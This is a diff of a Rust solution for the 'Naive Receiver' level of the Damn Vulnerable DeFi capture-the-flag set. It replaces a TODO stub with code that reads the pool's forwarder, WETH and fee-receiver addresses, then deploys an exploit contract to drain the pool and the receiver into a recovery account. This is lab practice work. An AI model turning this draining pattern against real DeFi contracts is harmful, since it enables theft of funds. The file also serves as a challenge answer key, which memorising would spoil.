@@ -1,16 +1,15 @@
-//! Solution scaffold for DVD — Naive Receiver.
+//! Damn Vulnerable DeFi — Naive Receiver.
 //!
-//! Goal: Empty the pool and the receiver, sending all 1,010 WETH to the
-//! recovery account (target.recovery) in at most two transactions.
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/naive-receiver/NaiveReceiverPool.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/naive-receiver/FlashLoanReceiver.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/naive-receiver/BasicForwarder.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/naive-receiver/Multicall.sol
+//! Empty the pool and the receiver into the recovery account.
 
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::naive_receiver::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    DvdExploits,
+    "out/DvdExploits.sol/DvdExploits.json"
+);
 
 pub struct Exploit;
 
@@ -23,8 +22,28 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let provider = offender.provider();
+        let pool = NaiveReceiverPool::new(target.address, provider.clone());
+        let weth = pool.weth().call().await?;
+        let forwarder = pool.trustedForwarder().call().await?;
+        let fee_receiver = pool.feeReceiver().call().await?;
+
+        let setup = crate::clanker::roles()?;
+        DvdExploits::deploy(setup.provider().clone())
+            .await?
+            .naiveReceiver(
+                target.address,
+                forwarder,
+                weth,
+                target.receiver,
+                fee_receiver,
+                target.recovery,
+            )
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
